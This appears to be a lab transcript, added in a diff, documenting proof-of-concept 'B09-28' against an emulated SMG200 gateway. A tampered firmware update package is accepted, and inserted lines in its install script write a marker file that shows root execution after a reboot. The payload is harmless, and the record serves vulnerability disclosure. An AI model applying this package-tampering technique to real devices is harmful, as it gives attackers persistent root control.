@@ -1,0 +1,62 @@
+# transcript.txt -- after the accepted update, reboot, and the next boot (same run, timestamps shortened)
+
+[09:25:05] $ ls -la /boot/image; cat /boot/image/buildinfo
+        (ls -la output omitted)
+BOARD_NAME=smg200
+SOFTTYPE=sip
+BUILD=3.20.5.4900
+TIMESTAMP=2023-03-03 16:38:50
+POC=B09-28-tampered-package (attacker modified)
+[exit code: 0, 0.6s]
+
+[09:25:06] $ md5sum /boot/image/*
+444aa13672a57338321005594dde5e50  /boot/image/buildinfo
+500faf10c3d32bcb0629fd31dd83ea06  /boot/image/smg200_devtree
+07e8e1b6a78908e5ca41b6ebf19f1baf  /boot/image/smg200_initrd
+720b3bacd155a54b2bc41d1164e4849a  /boot/image/smg200_kernel
+[exit code: 0, 1.3s]
+
+host-side md5 of the files inside the forged package (poc/manifest.json):
+{
+  "buildinfo": "444aa13672a57338321005594dde5e50",
+  "smg200_devtree": "500faf10c3d32bcb0629fd31dd83ea06",
+  "smg200_fs": "ea0ed1fe530ccb9d43cda9c3b8c8901c",
+  "smg200_fs_upd": "b4b1d0063bdec5afeee06a009909d5e5",
+  "smg200_initrd": "07e8e1b6a78908e5ca41b6ebf19f1baf",
+  "smg200_kernel": "720b3bacd155a54b2bc41d1164e4849a",
+  "version": "d33fe8850605cfc43ebc2f7602ac720f"
+}
+
+[09:25:07] $ md5sum /tmp/fs/install; grep -n 'B09-28' /tmp/fs/install; head -7 /tmp/fs/install
+        (fs/install line 6 and the head output omitted)
+13c19f7539cb7a90914dd6c5596ffd1c  /tmp/fs/install
+2:# --- B09-28 PoC payload: inserted by the attacker, absent from the vendor package ---
+3:echo "B09-28-PoC: attacker code executed as [$(id)] from /tmp/fs/install"
+4:echo "B09-28-PoC: attacker code executed as [$(id)] from /tmp/fs/install" > /etc/lab_poc_marker
+[exit code: 0, 0.6s]
+
+[09:25:07] $ test -e /etc/lab_poc_marker && cat /etc/lab_poc_marker || echo '(marker absent before reboot: rc.params only runs /tmp/fs/install at boot)'
+(marker absent before reboot: rc.params only runs /tmp/fs/install at boot)
+[exit code: 0, 0.6s]
+
+[09:25:09] $ reboot -f   (typed on the operator console; QEMU runs without -no-reboot, the guest restarts)
+[09:25:35] guest came back after the reboot: True (26s); uptime now ['23'] s, before the reboot 193 s
+[09:25:40] guest is up after 6s (vendor rc.params installed /usr/bin/smg/webspp, eth0 has 192.168.1.2 and the default route)
+
+[09:25:40] $ cat /etc/lab_poc_marker
+B09-28-PoC: attacker code executed as [uid=0(root) gid=0(root)] from /tmp/fs/install
+[exit code: 0, 0.6s]
+
+[09:25:41] $ ls -la /tmp/disk/lab/; cat /tmp/disk/lab/proof_after_reboot.txt
+total 12
+drwxr-xr-x    2 root     root          4096 Jan  1  1970 .
+drwxr-xr-x    9 root     root          4096 Jan  1  1970 ..
+-rw-r--r--    1 root     root            85 Jan  1  1970 proof_after_reboot.txt
+B09-28-PoC: attacker code executed as [uid=0(root) gid=0(root)] from /tmp/fs/install
+[exit code: 0, 0.6s]
+
+# console.log -- vendor serial console (ttyAMA0), boot #2 (the reboot above):
+ 3235  Applying rc.params
+ 3236  Install fs...
+ 3237  B09-28-PoC: attacker code executed as [uid=0(root) gid=0(root)] from /tmp/fs/install
+ 3238  Install filesystem...
